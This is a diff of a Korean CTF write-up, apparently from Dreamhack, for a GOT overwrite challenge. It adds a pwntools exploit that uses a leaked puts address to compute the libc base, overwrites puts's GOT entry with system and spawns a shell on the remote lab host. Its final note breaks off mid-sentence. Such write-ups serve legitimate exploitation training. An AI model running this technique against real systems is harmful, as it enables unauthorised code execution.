@@ -8,13 +8,36 @@ updated: 2026-12-08
 # 원본: https://app.notion.com/p/GOT_overwrite-430830f66e3d8069ace1da400cae0d61
 ---
 # Structure
+![main()](4a87c09206.png)
+main() 함수에서
 <empty-block/>
 <empty-block/>
 # Vuln
 # Exploit
-<empty-block/>
+```python
+from pwn import *
+
+# p = process('./got_overwrite')
+p = remote('host3.dreamhack.games', 19263)
+e = ELF('./GOT_overwrite/got_overwrite')
+libc = ELF('./GOT_overwrite/libc.so.6')
+
+puts_off = libc.sym['puts']
+system_off = libc.sym['system']
+
+p.recvuntil(b'puts: ')
+puts_addr = int(p.recvline().strip(), 16)
+libc_base = puts_addr - puts_off
+system_addr = p64(libc_base + system_off)
+
+p.sendafter(b'command: ', b'/bin/sh')
+p.sendafter(b'where: ', p64(e.got['puts']))
+p.sendafter(b'value: ', system_addr)
+p.interactive()
+```
+따라서 
 <empty-block/>
 ![](27963aee20.png)
 플래그를 얻을 수 있다.
 # Notes
-<empty-block/>
+read()로 정확한 바이트만 입력을 받을 시에는 sendline으로 보내면 개행이 밀려 다음 입력으로 들어가니 sendafter()나
